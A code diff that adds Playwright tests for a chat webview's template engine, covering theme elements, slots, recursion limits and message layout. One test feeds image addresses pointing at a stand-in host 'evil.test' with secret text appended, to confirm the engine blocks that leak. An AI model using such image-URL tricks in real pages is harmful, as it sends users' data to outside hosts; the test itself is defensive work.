@@ -31,17 +31,17 @@ async function boot(page) {
 }
 
 /** Runs template.js in the page: compile [src] and mount it with [data]. */
-async function mountTemplate(page, src, data) {
-  return page.evaluate(async ({ src, data }) => {
+async function mountTemplate(page, src, data, elements) {
+  return page.evaluate(async ({ src, data, elements }) => {
     const T = await import('/assets/chat_webview/chrome/template.js');
     const box = document.createElement('div');
     box.id = 'tpl-box';
     document.body.appendChild(box);
-    const tpl = T.compile(src);
+    const tpl = T.compile(src, elements);
     const view = T.mount(tpl, data, box, null, {});
     window.__view = view;
     return { errors: tpl.errors, html: box.innerHTML };
-  }, { src, data });
+  }, { src, data, elements });
 }
 
 test('bindings, conditions and lists render and follow the data', async ({ page }) => {
@@ -571,4 +571,73 @@ test("a theme's content CSS restyles prose but not a card's own classes", async 
       pre: pre ? getComputedStyle(pre).backgroundColor : null,
     };
   })).toEqual({ frame: '5px', lcd: 'rgb(26, 36, 14)', pre: 'rgb(1, 2, 3)' });
+});
+
+/* ---------- The theme's own elements ---------- */
+
+test('a theme element takes attributes as data, a slot, and follows updates', async ({ page }) => {
+  await boot(page);
+  const first = await mountTemplate(page, `
+    <g-use element="panel" title="{{name}}" items="{{tags}}" tone="hot">
+      <g-use element="chip" g-each="tags" g-as="t" label="{{t.label}}"></g-use>
+      <em>{{name}}</em>
+    </g-use>
+    <g-use element="panel" g-if="!name"></g-use>
+    <g-use element="panel" g-else title="x{{name}}"></g-use>`,
+  { name: 'Alice', tags: [{ label: 'a' }, { label: 'b' }] },
+  {
+    panel: '<section class="{{tone}}"><h3>{{title}}</h3><i g-if="items">{{items.length}}</i><g-slot>empty</g-slot></section>',
+    chip: '<span>{{label}}</span>',
+  });
+  expect(first.errors).toEqual([]);
+  const flat = (h) => h.replace(/>\s+/g, '>').replace(/\s+</g, '<');
+  expect(flat(first.html)).toContain(
+    '<section class="hot"><h3>Alice</h3><i>2</i><span>a</span><span>b</span><em>Alice</em></section>');
+  expect(flat(first.html)).toContain('<h3>xAlice</h3>empty</section>');
+  const next = await page.evaluate(() => {
+    window.__view.update({ name: 'Bob', tags: [{ label: 'z' }] });
+    return document.getElementById('tpl-box').innerHTML;
+  });
+  expect(flat(next)).toContain('<h3>Bob</h3><i>1</i><span>z</span><em>Bob</em>');
+});
+
+test('elements that loop, blow up or are missing draw nothing', async ({ page }) => {
+  await boot(page);
+  const elements = { a: '<b>a</b><g-use element="b"></g-use>', b: '<g-use element="a"></g-use>' };
+  for (let i = 0; i < 12; i++) elements[`x${i}`] = `<g-use element="x${i + 1}"></g-use>`.repeat(8);
+  elements.x12 = '<p>x</p>';
+  const out = await mountTemplate(page,
+    '<g-use element="a"></g-use><g-use element="x0"></g-use><g-use element="nope"></g-use><g-use></g-use><p>ok</p>',
+    {}, elements);
+  expect(out.html).toBe('<b>a</b><p>ok</p>');
+  expect(out.errors.join('\n')).toMatch(/uses itself[\s\S]*too large[\s\S]*no element "nope"[\s\S]*needs an element/);
+});
+
+test('an element cannot turn text into a picture address', async ({ page }) => {
+  await boot(page);
+  const out = await mountTemplate(page, `
+    <g-use element="outer" pic="https://evil.test/?{{text}}"></g-use>
+    <g-use element="outer" pic="https://evil.test/x"></g-use>
+    <g-use element="outer" pic="{{text ? 'https://evil.test/y' : ''}}"></g-use>
+    <g-use element="outer" pic="{{who.avatar}}"></g-use>
+    <g-use element="face" of="{{who}}"></g-use>`,
+  { text: 'secret', who: { avatar: 'data:image/png;base64,AAAA' } },
+  { outer: '<g-use element="inner" src2="{{pic}}"></g-use>', inner: '<img src="{{src2}}">', face: '<img src="{{of.avatar}}">' });
+  expect(out.html).not.toContain('evil');
+  expect(out.html.match(/data:image\/png/g)).toHaveLength(2);
+});
+
+test('a message template places pieces and actions through an element', async ({ page }) => {
+  await boot(page);
+  await page.evaluate(() => {
+    window.bridge.setThemeLayout(JSON.stringify({
+      message: '<g-use element="frame"><g-part name="content"></g-part></g-use>',
+      elements: { frame: '<div class="fr"><button class="re" g-action="regenerate">r</button><g-slot></g-slot></div>' },
+    }));
+    window.__set([window.__M('m1', 'assistant', 'hello')]);
+  });
+  const frame = page.locator('.message-section .fr');
+  await expect(frame).toHaveCount(1);
+  await expect(frame.locator('.msg-content-stack')).toHaveCount(1);
+  await expect(frame.locator('.re')).toHaveAttribute('data-message-id', 'm1');
 });
